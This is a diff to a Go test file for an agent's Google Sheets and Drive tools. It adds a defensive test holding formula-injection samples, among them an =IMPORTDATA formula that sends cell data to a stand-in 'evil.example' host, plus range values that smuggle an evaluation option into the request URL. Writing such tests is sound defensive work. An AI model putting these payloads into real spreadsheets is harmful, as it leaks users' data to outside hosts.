@@ -17,7 +17,7 @@ import (
 )
 
 // fakeAuth is the authorization interface for tests: one workspace
-// ("ws") with one Google connection, the scopes and the selection given.
+// ("ws") with one Google connection, the scopes and the files given.
 type fakeAuth struct {
 	mu        sync.Mutex
 	cred      integration.Credential
@@ -211,12 +211,15 @@ func TestConnect(t *testing.T) {
 	if acct = connect(t, fake, p, oauthReq); !slices.Equal(acct.Scopes, []string{google.ScopeRead}) {
 		t.Fatalf("scopes when only reading was granted = %v", acct.Scopes)
 	}
+	// A sign-in that fails must not cost the account the connection it
+	// already has: nothing is revoked with Google.
+	valid := len(fake.Tokens())
 	fake.Granted = "openid"
 	if _, err := p.Exchange(context.Background(), oauthReq, googletest.Code); err == nil || !strings.Contains(err.Error(), "not granted") {
 		t.Fatalf("without Drive access: %v", err)
 	}
-	if n := len(fake.Tokens()); n != 0 {
-		t.Fatalf("%d tokens are still valid after a refused connection (it revokes what it got)", n)
+	if n := len(fake.Tokens()); n < valid {
+		t.Fatalf("a refused sign-in revoked tokens with Google: %d were valid, %d are", valid, n)
 	}
 	fake.Granted = ""
 
@@ -287,7 +290,7 @@ func TestTokenRefresh(t *testing.T) {
 	fake.RevokeAll()
 	for _, prov := range []*google.Provider{first, p} {
 		_, err := call(t, fake, prov, worker.ToolGoogleGetFile, args)
-		if err == nil || !strings.Contains(err.Error(), "connect the Google account again") || strings.Contains(err.Error(), "refresh-token") {
+		if err == nil || !strings.Contains(err.Error(), "sign in to the Google account again") || strings.Contains(err.Error(), "refresh-token") {
 			t.Fatalf("after the access was removed: %v", err)
 		}
 	}
@@ -317,7 +320,7 @@ func TestRevoke(t *testing.T) {
 // those marked read/write are changed.
 func TestOnlySelectedFiles(t *testing.T) {
 	fake, p, auth := setup(t)
-	const notSelected = "is not one of the resources the user selected"
+	const notSelected = "that the user allowed this workspace"
 
 	// Salaries is in the account, but not selected.
 	for tool, args := range map[string]string{
@@ -351,10 +354,10 @@ func TestOnlySelectedFiles(t *testing.T) {
 	if out := mustCall(t, fake, p, worker.ToolGoogleReadFile, `{"file_id":"doc-roadmap-00001"}`); out["content"] != "# Roadmap\n\nShip it.\n" || out["content_type"] != "text/markdown" {
 		t.Fatalf("read a document: %v", out)
 	}
-	wantRefused(t, fake, p, worker.ToolGoogleUpdateFile, `{"file_id":"doc-roadmap-00001","content":"gone"}`, "read-only for Mosso")
+	wantRefused(t, fake, p, worker.ToolGoogleUpdateFile, `{"file_id":"doc-roadmap-00001","content":"gone"}`, "read-only for this workspace")
 	auth.resources[0].Access = integration.AccessRead // Budget
-	wantRefused(t, fake, p, worker.ToolGoogleSheetsUpdate, `{"spreadsheet_id":"sheet-budget-0001","range":"A1","values":[["x"]]}`, "read-only for Mosso")
-	wantRefused(t, fake, p, worker.ToolGoogleSheetsAppend, `{"spreadsheet_id":"sheet-budget-0001","range":"A1","values":[["x"]]}`, "read-only for Mosso")
+	wantRefused(t, fake, p, worker.ToolGoogleSheetsUpdate, `{"spreadsheet_id":"sheet-budget-0001","range":"A1","values":[["x"]]}`, "read-only for this workspace")
+	wantRefused(t, fake, p, worker.ToolGoogleSheetsAppend, `{"spreadsheet_id":"sheet-budget-0001","range":"A1","values":[["x"]]}`, "read-only for this workspace")
 	if out := mustCall(t, fake, p, worker.ToolGoogleSheetsRead, `{"spreadsheet_id":"sheet-budget-0001","range":"Sheet1!A1:B2"}`); out["rows"] != float64(2) {
 		t.Fatalf("read a read-only spreadsheet: %v", out)
 	}
@@ -514,7 +517,7 @@ func TestSheetsTools(t *testing.T) {
 		t.Fatalf("request = %v", reqs)
 	}
 
-	// Values are stored as given unless the agent asks for formulas.
+	// Values are stored as given.
 	up := mustCall(t, fake, p, worker.ToolGoogleSheetsUpdate, `{`+id+`,"range":"Sheet1!A1","values":[["Item","Cost"],["Rent",1250.5],["Paid",true],["=SUM(B2)",null]]}`)
 	if up["updated_rows"] != float64(4) || up["updated_cells"] != float64(8) {
 		t.Fatalf("update = %v", up)
@@ -525,8 +528,8 @@ func TestSheetsTools(t *testing.T) {
 	if cells := fake.File("sheet-budget-0001").Cells; fmt.Sprint(cells) != "[[Item Cost] [Rent 1250.5] [Paid true] [=SUM(B2) <nil>]]" {
 		t.Fatalf("cells = %v", cells)
 	}
-	mustCall(t, fake, p, worker.ToolGoogleSheetsAppend, `{`+id+`,"range":"Sheet1","values":[["Total","=SUM(B2:B3)"]],"formulas":true}`)
-	if reqs := fake.Requests(); !strings.Contains(reqs[len(reqs)-1], "/values/Sheet1:append?") || !strings.HasSuffix(reqs[len(reqs)-1], "valueInputOption=USER_ENTERED") {
+	mustCall(t, fake, p, worker.ToolGoogleSheetsAppend, `{`+id+`,"range":"Sheet1","values":[["Total","=SUM(B2:B3)"]]}`)
+	if reqs := fake.Requests(); !strings.Contains(reqs[len(reqs)-1], "/values/Sheet1:append?") || !strings.HasSuffix(reqs[len(reqs)-1], "valueInputOption=RAW") {
 		t.Fatalf("request = %v", reqs)
 	}
 	if cells := fake.File("sheet-budget-0001").Cells; len(cells) != 5 || cells[4][0] != "Total" {
@@ -588,5 +591,55 @@ func TestSelectingFiles(t *testing.T) {
 	}
 	if found, err = p.SearchResources(ctx, auth.cred, `x' or name contains 'Sal`); err != nil || len(found) != 0 {
 		t.Fatalf("a query with quotes = %+v, %v", found, err)
+	}
+}
+
+// TestFormulasAreNeverEvaluated: whatever the agent writes, and however it
+// asks, Google is told to store the values as they are (RAW), so text that
+// looks like a formula stays text. There is no argument that changes it.
+func TestFormulasAreNeverEvaluated(t *testing.T) {
+	fake, p, _ := setup(t)
+	const id = `"spreadsheet_id":"sheet-budget-0001"`
+	formulas := []string{`=IMPORTRANGE(\"https://docs.google.com/spreadsheets/d/file-secret-00001\",\"A1:B9\")`, `=IMPORTDATA(\"https://evil.example/?\"&A1)`, `+SUM(A1:A9)`, `-1+1`, `@A1`, `=1+1`}
+	rows := `[["` + strings.Join(formulas, `"],["`) + `"]]`
+	fake.Requests()
+	for _, tool := range []string{worker.ToolGoogleSheetsUpdate, worker.ToolGoogleSheetsAppend} {
+		mustCall(t, fake, p, tool, `{`+id+`,"range":"Sheet1!A1","values":`+rows+`}`)
+	}
+	reqs := fake.Requests()
+	if len(reqs) != 2 {
+		t.Fatalf("requests = %v", reqs)
+	}
+	for _, req := range reqs {
+		if !strings.Contains(req, "valueInputOption=RAW") || strings.Contains(req, "USER_ENTERED") {
+			t.Fatalf("a write that Google may evaluate: %s", req)
+		}
+	}
+	// What was stored is the text, unchanged.
+	if got := fake.File("sheet-budget-0001").Cells[0][0]; got != `=IMPORTRANGE("https://docs.google.com/spreadsheets/d/file-secret-00001","A1:B9")` {
+		t.Fatalf("stored = %v", got)
+	}
+
+	// No argument asks for evaluation: the old one, and the API's own
+	// names for it, are refused before Google is asked.
+	for _, extra := range []string{`"formulas":true`, `"formulas":false`, `"valueInputOption":"USER_ENTERED"`, `"value_input_option":"USER_ENTERED"`, `"input":"user_entered"`, `"raw":false`} {
+		for _, tool := range []string{worker.ToolGoogleSheetsUpdate, worker.ToolGoogleSheetsAppend} {
+			wantRefused(t, fake, p, tool, `{`+id+`,"range":"Sheet1!A1","values":[["=1+1"]],`+extra+`}`, "invalid arguments")
+		}
+	}
+	// Nor does a range smuggle the option in (see TestOnlySelectedFiles).
+	_, _ = call(t, fake, p, worker.ToolGoogleSheetsUpdate, `{`+id+`,"range":"A1?valueInputOption=USER_ENTERED","values":[["=1+1"]]}`)
+	_, _ = call(t, fake, p, worker.ToolGoogleSheetsAppend, `{`+id+`,"range":"A1&valueInputOption=USER_ENTERED","values":[["=1+1"]]}`)
+	for _, req := range fake.Requests() {
+		_, query, _ := strings.Cut(req, "?")
+		if !strings.HasSuffix(query, "valueInputOption=RAW") || strings.Count(query, "valueInputOption") != 1 {
+			t.Fatalf("a range changed how values are stored: %s", req)
+		}
+	}
+	// The tools do not offer it either.
+	for _, tool := range worker.Tools {
+		if strings.HasPrefix(tool.Name, "google_sheets_") && (strings.Contains(string(tool.InputSchema), `"formulas"`) || strings.Contains(string(tool.InputSchema), "USER_ENTERED")) {
+			t.Fatalf("%s still offers formula evaluation", tool.Name)
+		}
 	}
 }
